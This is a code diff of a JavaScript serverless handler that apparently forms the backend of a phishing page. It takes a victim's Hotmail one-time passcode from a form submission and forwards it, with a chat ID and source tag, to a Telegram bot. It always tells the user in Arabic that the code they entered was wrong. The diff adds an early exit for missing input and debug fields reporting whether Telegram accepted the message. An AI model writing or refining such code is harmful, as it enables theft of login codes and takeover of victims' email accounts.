@@ -16,24 +16,35 @@ export default async function handler(req, res) {
   const otp = String(body?.otp || '').trim();
   const source = String(body?.source || 'manual').trim();
 
-  let sent = false;
-  if (chatId && otp) {
-    const text = `Hotmail OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
-    try {
-      const tgRes = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-        body: new URLSearchParams({ chat_id: chatId, text }).toString()
-      });
-      const tgData = await tgRes.json();
-      sent = Boolean(tgData && tgData.ok);
-    } catch (_) {
-      sent = false;
-    }
+  if (!chatId || !otp) {
+    return res.status(400).json({
+      sent: false,
+      debug: 'missing_chat_id_or_otp',
+      message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
+    });
   }
 
-  return res.status(200).json({
-    sent,
-    message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
-  });
+  const text = `Hotmail OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
+
+  try {
+    const tgRes = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: new URLSearchParams({ chat_id: chatId, text }).toString()
+    });
+    const tgData = await tgRes.json();
+
+    return res.status(200).json({
+      sent: Boolean(tgData && tgData.ok),
+      tg_status: tgRes.status,
+      tg_description: tgData?.description || null,
+      message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
+    });
+  } catch (err) {
+    return res.status(200).json({
+      sent: false,
+      debug: String(err?.message || err),
+      message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
+    });
+  }
 }
